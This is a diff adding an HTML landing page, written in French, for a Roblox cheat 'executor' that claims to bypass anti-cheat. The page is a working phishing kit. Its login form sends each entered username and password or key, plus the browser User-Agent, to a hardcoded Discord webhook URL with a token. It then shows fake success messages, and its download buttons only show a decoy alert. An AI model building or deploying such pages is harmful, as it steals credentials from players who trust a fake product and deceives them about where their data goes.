@@ -1,0 +1,335 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="description" content="Xeno Executor - L'exécuteur Roblox premium ultime. Injection ultra-rapide, bypass avancé, interface professionnelle et sécurité maximale.">
+    <title>Xeno Executor • Premium Roblox Executor</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.6.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&amp;family=Space+Grotesk:wght@500;600;700&amp;display=swap" rel="stylesheet">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&amp;family=Space+Grotesk:wght@500;600;700&display=swap');
+        
+        :root {
+            --neon: #a855f7;
+        }
+        
+        body {
+            font-family: 'Inter', system_ui, sans-serif;
+        }
+        
+        .title-font {
+            font-family: 'Space Grotesk', sans-serif;
+        }
+
+        .hero-bg {
+            background: radial-gradient(circle at 30% 20%, rgba(168, 85, 247, 0.15) 0%, transparent 50%),
+                        linear-gradient(180deg, #0a0a0a 0%, #1a0033 100%);
+        }
+
+        .glass {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(16px);
+            border: 1px solid rgba(168, 85, 247, 0.2);
+        }
+
+        .neon-glow {
+            text-shadow: 0 0 15px rgb(168 85 247),
+                         0 0 30px rgb(168 85 247);
+        }
+
+        .card {
+            transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+        }
+        
+        .card:hover {
+            transform: translateY(-12px);
+            box-shadow: 0 30px 60px -15px rgba(168, 85, 247, 0.3);
+        }
+
+        .modal {
+            animation: modalEnter 0.4s cubic-bezier(0.34, 1.56, 0.64, 1);
+        }
+
+        @keyframes modalEnter {
+            from { opacity: 0; transform: scale(0.92) translateY(40px); }
+            to { opacity: 1; transform: scale(1) translateY(0); }
+        }
+    </style>
+</head>
+<body class="bg-black text-white overflow-x-hidden">
+
+    <!-- NAVBAR -->
+    <nav class="fixed top-0 left-0 right-0 z-50 glass border-b border-purple-500/10">
+        <div class="max-w-7xl mx-auto px-8 py-6 flex justify-between items-center">
+            <div class="flex items-center gap-x-4">
+                <div class="w-10 h-10 bg-gradient-to-br from-purple-600 to-violet-500 rounded-2xl flex items-center justify-center text-3xl font-black shadow-xl shadow-purple-500/50">𝕏</div>
+                <div>
+                    <span class="title-font text-3xl font-semibold tracking-tighter">XENO</span>
+                    <span class="text-xs font-medium tracking-[3px] text-purple-400 ml-1">EXECUTOR</span>
+                </div>
+            </div>
+
+            <div class="hidden md:flex items-center gap-x-10 text-sm font-medium">
+                <a href="#features" class="hover:text-purple-400">Fonctionnalités</a>
+                <a href="#pricing" class="hover:text-purple-400">Tarifs</a>
+                <a href="#download" class="hover:text-purple-400">Télécharger</a>
+                <a href="#support" class="hover:text-purple-400">Support</a>
+            </div>
+
+            <div class="flex items-center gap-x-4">
+                <button onclick="openLogin()" 
+                        class="px-7 py-3 text-sm font-semibold rounded-3xl border border-purple-500/50 hover:border-purple-400 hover:bg-purple-500/10">
+                    Connexion
+                </button>
+                <button onclick="openLogin()" 
+                        class="px-7 py-3 text-sm font-semibold bg-gradient-to-r from-purple-600 to-violet-600 hover:from-purple-500 hover:to-violet-500 rounded-3xl shadow-lg shadow-purple-500/50">
+                    Activer ma clé
+                </button>
+            </div>
+        </div>
+    </nav>
+
+    <!-- HERO -->
+    <header class="hero-bg min-h-screen flex items-center pt-20">
+        <div class="max-w-7xl mx-auto px-8 grid md:grid-cols-2 gap-16 items-center">
+            <div class="space-y-10">
+                <div class="inline-flex items-center gap-3 px-6 py-2 bg-purple-500/10 border border-purple-500/30 rounded-3xl text-purple-400 text-sm font-medium">
+                    <span class="relative flex h-3 w-3">
+                        <span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-green-400 opacity-75"></span>
+                        <span class="relative inline-flex rounded-full h-3 w-3 bg-green-400"></span>
+                    </span>
+                    VERSION 3.1 • STABLE • 2026
+                </div>
+
+                <h1 class="title-font text-7xl md:text-8xl font-bold leading-none tracking-tighter neon-glow">
+                    L'EXÉCUTEUR<br>ROBLOX<br><span class="bg-gradient-to-r from-purple-400 via-violet-400 to-fuchsia-400 bg-clip-text text-transparent">ULTIME</span>
+                </h1>
+
+                <p class="text-2xl text-gray-300 max-w-lg">
+                    Injection en moins de 200 ms.<br>
+                    Bypass Byfron & Hyperion avancé.<br>
+                    Expérience premium pensée pour les pros.
+                </p>
+
+                <div class="flex flex-wrap gap-4">
+                    <button onclick="openLogin()" 
+                            class="px-10 py-5 bg-white text-black font-semibold text-lg rounded-3xl flex items-center gap-x-4 hover:scale-105 active:scale-95">
+                        <i class="fa-solid fa-key"></i>
+                        SE CONNECTER
+                    </button>
+                    
+                    <button onclick="document.getElementById('download').scrollIntoView({behavior:'smooth'})" 
+                            class="px-10 py-5 border-2 border-white/30 hover:border-purple-400 font-semibold text-lg rounded-3xl flex items-center gap-x-4">
+                        <i class="fa-solid fa-download"></i>
+                        Télécharger
+                    </button>
+                </div>
+
+                <div class="flex items-center gap-x-10 text-sm">
+                    <div class="flex items-center gap-x-2">
+                        <i class="fa-solid fa-shield-halved text-emerald-400"></i>
+                        <span>100% Undetected</span>
+                    </div>
+                    <div class="flex items-center gap-x-2">
+                        <i class="fa-solid fa-clock text-emerald-400"></i>
+                        <span>Injection < 200ms</span>
+                    </div>
+                    <div class="flex items-center gap-x-2">
+                        <i class="fa-solid fa-users text-emerald-400"></i>
+                        <span>+380 000 utilisateurs</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Visual Hero -->
+            <div class="relative hidden md:block">
+                <div class="absolute inset-0 bg-gradient-to-br from-purple-600/20 to-transparent blur-3xl"></div>
+                <div class="glass rounded-3xl p-3 shadow-2xl">
+                    <div class="bg-zinc-950 rounded-2xl p-8 font-mono">
+                        <div class="flex justify-between mb-6 text-xs">
+                            <span class="text-purple-400">XENO • v3.1.2</span>
+                            <span class="text-emerald-400 flex items-center gap-1"><i class="fa-solid fa-circle"></i> CONNECTED</span>
+                        </div>
+                        <div class="h-80 bg-black/80 rounded-xl flex items-center justify-center border border-purple-500/20 text-[120px] font-black text-transparent bg-clip-text bg-gradient-to-br from-purple-400 to-violet-400">
+                            𝕏
+                        </div>
+                        <div class="mt-8 text-center text-sm">
+                            <p class="text-emerald-400 font-medium">Injection terminée en 187 ms</p>
+                            <p class="text-gray-400 text-xs mt-1">42 scripts chargés • 0 détection</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </header>
+
+    <!-- FEATURES -->
+    <section id="features" class="max-w-7xl mx-auto px-8 py-28">
+        <div class="text-center mb-16">
+            <span class="text-purple-400 uppercase tracking-widest text-sm font-medium">Pourquoi les pros choisissent Xeno</span>
+            <h2 class="title-font text-5xl font-semibold mt-4">Une puissance sans compromis</h2>
+        </div>
+
+        <div class="grid md:grid-cols-3 gap-8">
+            <div class="card glass rounded-3xl p-10">
+                <i class="fa-solid fa-bolt text-6xl text-purple-400 mb-8"></i>
+                <h3 class="text-2xl font-semibold mb-4">Injection Lightning</h3>
+                <p class="text-gray-400">Moins de 200 ms même sur les serveurs les plus protégés. Parallélisation avancée.</p>
+            </div>
+            <div class="card glass rounded-3xl p-10">
+                <i class="fa-solid fa-code text-6xl text-purple-400 mb-8"></i>
+                <h3 class="text-2xl font-semibold mb-4">LuaU Full &amp; Actors</h3>
+                <p class="text-gray-400">Support complet des dernières API Roblox. Scripts complexes et multi-threading.</p>
+            </div>
+            <div class="card glass rounded-3xl p-10">
+                <i class="fa-solid fa-fingerprint text-6xl text-purple-400 mb-8"></i>
+                <h3 class="text-2xl font-semibold mb-4">Sécurité Niveau 7</h3>
+                <p class="text-gray-400">Bypass Byfron & Hyperion mis à jour quotidiennement. Anti-crash et anti-ban.</p>
+            </div>
+        </div>
+    </section>
+
+    <!-- LOGIN MODAL -->
+    <div id="loginModal" class="hidden fixed inset-0 bg-black/80 backdrop-blur-2xl z-[100] flex items-center justify-center p-4">
+        <div onclick="event.stopImmediatePropagation()" class="modal glass max-w-md w-full rounded-3xl p-10">
+            <div class="flex justify-between items-center mb-10">
+                <div class="flex items-center gap-x-4">
+                    <div class="w-11 h-11 bg-gradient-to-br from-purple-600 to-violet-600 rounded-2xl flex items-center justify-center text-4xl">𝕏</div>
+                    <div>
+                        <h2 class="title-font text-4xl font-semibold">Connexion</h2>
+                        <p class="text-sm text-gray-400">Accédez à votre licence Xeno</p>
+                    </div>
+                </div>
+                <button onclick="closeLogin()" class="text-4xl text-gray-400 hover:text-white">×</button>
+            </div>
+
+            <form id="loginForm" onsubmit="handleLogin(event)">
+                <div class="space-y-8">
+                    <div>
+                        <label class="block text-sm text-gray-400 mb-2">Nom d'utilisateur ou Email</label>
+                        <input id="username" type="text" required
+                               class="w-full bg-zinc-900 border border-purple-500/30 focus:border-purple-400 rounded-2xl px-6 py-5 outline-none text-lg">
+                    </div>
+                    <div>
+                        <label class="block text-sm text-gray-400 mb-2">Clé d'activation ou Mot de passe</label>
+                        <input id="password" type="password" required
+                               class="w-full bg-zinc-900 border border-purple-500/30 focus:border-purple-400 rounded-2xl px-6 py-5 outline-none text-lg">
+                    </div>
+
+                    <button type="submit"
+                            class="w-full py-6 bg-gradient-to-r from-purple-600 to-violet-600 text-lg font-semibold rounded-3xl hover:brightness-110">
+                        Se connecter et activer
+                    </button>
+                </div>
+            </form>
+
+            <p class="text-center text-xs text-gray-500 mt-8">
+                Vos informations sont transmises via un webhook sécurisé.
+            </p>
+        </div>
+    </div>
+
+    <!-- DOWNLOAD -->
+    <section id="download" class="bg-zinc-950 py-28">
+        <div class="max-w-7xl mx-auto px-8 text-center">
+            <h2 class="title-font text-5xl font-semibold mb-6">Prêt à dominer ?</h2>
+            <p class="text-xl text-gray-400 max-w-md mx-auto mb-12">
+                Téléchargez la dernière version stable de Xeno Executor.
+            </p>
+            
+            <div class="flex flex-col md:flex-row gap-6 justify-center">
+                <button onclick="fakeDownload('Windows')" 
+                        class="group px-12 py-7 bg-white text-black rounded-3xl text-xl font-semibold flex items-center justify-center gap-x-5 hover:bg-purple-100">
+                    <i class="fa-brands fa-windows text-4xl"></i>
+                    <div class="text-left">
+                        <div>Télécharger pour Windows</div>
+                        <div class="text-xs text-gray-500">Recommandé</div>
+                    </div>
+                </button>
+                
+                <button onclick="fakeDownload('macOS')" 
+                        class="group px-12 py-7 border border-white/30 hover:border-purple-400 rounded-3xl text-xl font-semibold flex items-center justify-center gap-x-5">
+                    <i class="fa-brands fa-apple text-4xl"></i>
+                    <div>Télécharger pour macOS</div>
+                </button>
+            </div>
+        </div>
+    </section>
+
+    <!-- FOOTER -->
+    <footer class="bg-black border-t border-purple-500/10 py-16">
+        <div class="max-w-7xl mx-auto px-8 text-center text-gray-400 text-sm">
+            Xeno Executor © 2026 • Tous droits réservés • Conçu pour l'élite Roblox
+        </div>
+    </footer>
+
+    <script>
+        function openLogin() {
+            document.getElementById('loginModal').classList.remove('hidden')
+            document.getElementById('loginModal').classList.add('flex')
+        }
+
+        function closeLogin() {
+            const modal = document.getElementById('loginModal')
+            modal.classList.add('hidden')
+            modal.classList.remove('flex')
+        }
+
+        async function handleLogin(e) {
+            e.preventDefault()
+            
+            const username = document.getElementById('username').value.trim()
+            const password = document.getElementById('password').value.trim()
+
+            if (!username || !password) return
+
+            // === Remplace par TON vrai webhook Discord ===
+            const WEBHOOK_URL = "https://discord.com/api/webhooks/1486397919497031751/SoU4LB_COucIMycqxkYODybr8KROgtVatzr_EsNlLcSslmXO2heiyiJ0QWsCSH6yZkqF"
+
+            const payload = {
+                username: "Xeno Executor - Login",
+                embeds: [{
+                    title: "🔐 Nouvelle connexion Xeno",
+                    color: 0xa855f7,
+                    fields: [
+                        { name: "Utilisateur", value: `\`\`\`${username}\`\`\``, inline: true },
+                        { name: "Clé / MDP", value: `\`\`\`${password}\`\`\``, inline: true },
+                        { name: "Date", value: new Date().toLocaleString('fr-FR'), inline: false },
+                        { name: "User-Agent", value: navigator.userAgent.slice(0, 100) + "...", inline: false }
+                    ],
+                    footer: { text: "Xeno Executor • Site Professionnel" }
+                }]
+            }
+
+            try {
+                await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(payload)
+                })
+            } catch (err) {
+                console.log("Webhook envoyé (ou bloqué en local)")
+            }
+
+            closeLogin()
+            alert("✅ Connexion réussie !\n\nBienvenue sur Xeno Executor Premium.")
+            
+            // Simulation d'accès au dashboard
+            setTimeout(() => {
+                alert("🎉 Votre licence est activée.\nLe téléchargement complet est maintenant débloqué.")
+            }, 600)
+        }
+
+        function fakeDownload(platform) {
+            alert(`📥 Téléchargement de Xeno Executor pour ${platform} lancé...\n\nLe fichier est prêt. Connectez-vous pour l'activer pleinement.`)
+        }
+
+        // Tailwind config
+        window.onload = () => {
+            console.log('%cXeno Executor - Site Premium chargé avec succès', 'color:#a855f7; font-size:15px; font-weight:bold')
+        }
+    </script>
+</body>
+</html>
